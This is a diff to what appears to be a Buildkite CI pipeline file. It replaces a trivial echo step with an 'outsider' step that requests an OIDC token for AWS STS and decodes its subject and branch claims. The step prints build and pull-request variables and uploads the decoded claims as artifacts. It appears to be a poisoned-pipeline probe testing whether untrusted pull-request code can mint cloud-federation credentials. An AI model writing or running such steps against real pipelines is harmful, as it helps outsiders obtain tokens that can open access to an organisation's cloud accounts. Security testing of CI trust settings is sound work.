@@ -1,3 +1,21 @@
 steps:
-  - label: "hello"
-    command: "echo upstream-step-ran"
+  - label: "outsider step 3 (oidc subject)"
+    agents:
+      queue: "hs-v-hosted"
+    command: |
+      set +e
+      echo "OUTSIDER-OIDC-PROBE org=$$BUILDKITE_ORGANIZATION_SLUG pipeline=$$BUILDKITE_PIPELINE_SLUG"
+      echo "BUILDKITE_BRANCH=$$BUILDKITE_BRANCH"
+      echo "BUILDKITE_PULL_REQUEST=$$BUILDKITE_PULL_REQUEST  BUILDKITE_PULL_REQUEST_REPO=$$BUILDKITE_PULL_REQUEST_REPO"
+      mkdir -p /tmp/l3; cd /tmp/l3
+      buildkite-agent oidc request-token --audience sts.amazonaws.com > oidc.txt 2>&1
+      python3 -c "
+      import json,base64
+      t=open('/tmp/l3/oidc.txt').read().strip()
+      p=t.split('.')[1]; p+='='*(-len(p)%4)
+      c=json.loads(base64.urlsafe_b64decode(p))
+      print('OIDC sub =', c.get('sub'))
+      print('build_branch =', c.get('build_branch'), ' build_source =', c.get('build_source'), ' runner_environment =', c.get('runner_environment'))
+      json.dump(c, open('/tmp/l3/oidc-claims.json','w'), indent=1)
+      " | tee claims.txt
+      buildkite-agent artifact upload "oidc-claims.json;claims.txt"
